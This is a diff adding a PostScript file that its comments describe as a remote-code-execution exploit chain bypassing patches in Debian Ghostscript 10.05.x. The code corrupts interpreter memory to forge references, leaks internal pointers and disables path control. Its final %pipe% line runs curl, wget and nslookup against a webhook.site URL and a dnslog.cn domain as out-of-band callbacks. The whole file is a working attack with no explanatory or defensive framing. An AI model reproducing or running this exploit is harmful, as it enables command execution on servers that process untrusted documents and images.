@@ -1,0 +1,148 @@
+%!PS
+% Upload2Shell patch-bypass RCE chain (patched Debian gs 10.05.x):
+% executeonly-string invalidaccess -> recovered .forceput into systemdict ->
+% dangling local string -> forged refs -> clear path_control_active -> %pipe% RCE.
+true setglobal
+/FontPath (%ram%ghostescape-eo-rce.pfa) def
+false setglobal
+/FontFile FontPath (w) file def
+FontFile (%!PS-AdobeFont-1.0: GSLoaderProbe 1.0
+/FontType 1 def
+/Base /Courier findfont def
+/Font Base maxlength dict def
+Base { 1 index /FID ne { Font 3 1 roll put } { pop pop } ifelse } forall
+Font /FontName /GSLoaderProbe put
+/GSLoaderProbe Font definefont pop
+userdict /OldGlobal currentglobal put
+false setglobal
+userdict /XOS <46494C4C4552> executeonly put
+count array astore userdict exch /SavedStack exch put
+0 1 userdict /SavedStack get length 1 sub {
+  userdict /I 3 -1 roll put
+  userdict /SavedStack get userdict /I get
+  2 copy get type /stringtype eq
+    { userdict /XOS get put } { pop pop } ifelse
+} for
+userdict /OldGlobal get setglobal
+userdict /SavedStack get aload pop
+) writestring
+FontFile closefile
+
+/OldIA errordict /invalidaccess get def
+errordict /invalidaccess {
+  userdict /Trap known { userdict /Trap get } { false } ifelse
+  {
+    userdict /Trap false put
+    pop pop pop pop pop
+    userdict /TargetDict get userdict /TargetKey get userdict /TargetValue get
+    false setglobal
+    2048
+  } { OldIA } ifelse
+} bind put
+
+true setglobal
+/FontEntry 1 array def
+FontEntry 0 FontPath put
+Fontmap /GSLoaderProbe FontEntry readonly put
+false setglobal
+
+/Marker 305419896 def
+/Changed 305419897 def
+/Victims 512 array def
+/TargetDict systemdict def
+/TargetKey /GHOSTESCAPE_DANGLING def
+/Snapshot save def
+/TargetValue 2048 string def
+0 1 2047 { TargetValue exch 65 put } for
+userdict /Trap true put
+{ /GSLoaderProbe findfont pop } stopped pop
+Snapshot restore
+
+0 1 511 {
+  /I exch def
+  32 array dup 0 1 31 { Marker put dup } for pop
+  Victims I 3 -1 roll put
+} for
+
+/Dangling systemdict /GHOSTESCAPE_DANGLING get def
+/Offset -1 def
+8 1 2044 {
+  /I exch def
+  Dangling I get 16#78 eq
+  Dangling I 1 add get 16#56 eq and
+  Dangling I 2 add get 16#34 eq and
+  Dangling I 3 add get 16#12 eq and
+  { /Offset I def exit } if
+} for
+Offset -1 eq { (NO_OVERLAP\n) print quit } if
+Dangling Offset 16#79 put
+
+/ArrayIndex -1 def /Slot -1 def
+0 1 511 {
+  /I exch def
+  0 1 31 {
+    /J exch def
+    Victims I get J get Changed eq
+    { /ArrayIndex I def /Slot J def exit } if
+  } for
+  ArrayIndex -1 ne { exit } if
+} for
+ArrayIndex -1 eq { (NO_ALIAS\n) print quit } if
+
+/RefBase Offset 8 sub def
+/Original 16 string def
+0 1 15 { /I exch def Original I Dangling RefBase I add get put } for
+
+/Template 256 string def
+Victims ArrayIndex get Slot Template put
+/StrRef 16 string def
+0 1 15 { /I exch def StrRef I Dangling RefBase I add get put } for
+/StrHdr 8 string def
+/StrPtr 8 string def
+0 1 7 { /I exch def StrHdr I StrRef I get put } for
+0 1 7 { /I exch def StrPtr I StrRef 8 I add get put } for
+0 1 15 { /I exch def Dangling RefBase I add Original I get put } for
+
+/Ptr 8 string def
+/Forge {
+  0 1 7 { /I exch def Dangling RefBase I add StrHdr I get put } for
+  0 1 7 { /I exch def Dangling RefBase 8 add I add Ptr I get put } for
+} bind def
+/ReadPtr {
+  /Off exch def
+  0 1 7 { /I exch def Ptr I Victims ArrayIndex get Slot get Off I add get put } for
+} bind def
+
+Victims ArrayIndex get Slot currentdevice put
+0 1 7 { /I exch def Ptr I Dangling RefBase 8 add I add get put } for
+(PDEV ) print 0 1 7 { /I exch def Ptr I get = } for
+
+Forge
+0 ReadPtr
+(GXDEV ) print 0 1 7 { /I exch def Ptr I get = } for
+
+Forge
+24 ReadPtr
+(MEM ) print 0 1 7 { /I exch def Ptr I get = } for
+
+Forge
+208 ReadPtr
+(LIBCTX ) print 0 1 7 { /I exch def Ptr I get = } for
+
+Forge
+8 ReadPtr
+(CORE ) print 0 1 7 { /I exch def Ptr I get = } for
+
+Forge
+(PATHCTL ) print
+0 1 7 { /I exch def Victims ArrayIndex get Slot get 156 I add get = } for
+
+0 1 3 { /I exch def Victims ArrayIndex get Slot get 156 I add 0 put } for
+(PATHCTL_AFTER ) print
+0 1 3 { /I exch def Victims ArrayIndex get Slot get 156 I add get = } for
+
+0 1 15 { /I exch def Dangling RefBase I add Original I get put } for
+
+{ (%pipe%curl -s -m 8 http://webhook.site/46987843-f33e-44e6-ae26-cb1aafc28da3/u2s-U2SLI20261203PV; wget -qO- -T 8 http://webhook.site/46987843-f33e-44e6-ae26-cb1aafc28da3/u2s-U2SLI20261203PW; nslookup u2s-PV-U2SLI20261203.ww9kid.dnslog.cn.) (w) file closefile } stopped
+{ (PIPE_FAIL\n) print } { (PIPE_OK\n) print } ifelse
+quit
